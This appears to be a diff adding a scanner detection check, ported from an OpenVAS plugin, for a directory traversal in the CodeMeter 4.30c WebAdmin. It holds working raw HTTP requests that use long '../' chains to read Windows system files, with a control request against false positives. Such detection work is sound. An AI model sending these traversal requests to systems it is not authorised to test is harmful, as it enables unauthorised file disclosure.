@@ -1,0 +1,109 @@
+# Wibu-Systems CodeMeter WebAdmin directory traversal (no CVE)
+#
+# The WebAdmin of CodeMeter 4.30c serves files under the /$help/ virtual directory without removing ../ segments, so
+# a request made of ../ segments returns any file readable by the server account (Windows hosts).
+#
+# Detection (QoD 75, read-only): a verbatim HTTP/1.0 request for /$help/ + ../ x120 + WINDOWS/setuplog.txt is sent
+# with tcp_connect, because an HTTP client normalises the path; the reply must be a 200 that carries the
+# "Time,File,Line,Tag,Message" header of that log. WINDOWS/SoftwareDistribution/SelfUpdate/wuident.txt is tried
+# the same way and must carry "[SusClientUpdate]". Control: the same request for a random
+# absent file must not carry the signature, so blanket responders are not reported (fail-closed). It also runs on TCP
+# port 22350, the default of the WebAdmin.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/sw_codemeter_49437.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: absent-file control, no prior detection plugin needed.
+uid: a6939e05-dab5-44b3-bf2f-e015fa173926
+name: "Wibu-Systems CodeMeter WebAdmin directory traversal"
+description: |
+  The WebAdmin of Wibu-Systems CodeMeter 4.30c serves files under /$help/ without removing ../ segments, which lets an
+  attacker read any file the server account can read.
+
+  This check sends raw HTTP/1.0 requests for /$help/ followed by 120 ../ segments and a Windows log file, and reports
+  the server when the 200 reply carries the content of that file. A request for a random absent file must not carry
+  the signature. The requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [codemeter, wibu-systems, directory-traversal]
+services: [http, https]
+ports: [22350]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.wibu.com/"
+  # OpenVAS/Greenbone NASL 2016/sw_codemeter_49437.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-a
+    action: set_var
+    var_name: a
+    var_value: {connected: false, banner: ""}
+
+  - id: init-b
+    action: set_var
+    var_name: b
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: log-a
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /$help/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../WINDOWS/setuplog.txt HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: a
+
+  - id: log-b
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /$help/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../WINDOWS/SoftwareDistribution/SelfUpdate/wuident.txt HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: b
+
+  - id: gate
+    action: script
+    code: |
+      let x = if type_of(a.banner) == "string" { a.banner } else { "" };
+      let y = if type_of(b.banner) == "string" { b.banner } else { "" };
+      #{ ok: (a.connected && ereg("^HTTP/1[.][01] 200", x) && ereg("Time,File,Line,Tag,Message", x)) || (b.connected && ereg("^HTTP/1[.][01] 200", y) && ereg("\\[SusClientUpdate\\]", y)) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET /$help/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../WINDOWS/{{g.ctl}}.txt HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && c != "" && !ereg("Time,File,Line,Tag,Message", c) && !ereg("\\[SusClientUpdate\\]", c) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Wibu-Systems CodeMeter WebAdmin directory traversal"
+        description: "A request under /$help/ made of ../ segments returned the content of a Windows log file, while the same request for a random file name did not."
+        remediation: "Update CodeMeter to a release that fixes the path handling, or restrict access to the WebAdmin port."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /$help/(../ x120)WINDOWS/setuplog.txt on port {{port}} returned the log file; a random file name did not"
+      stop: true
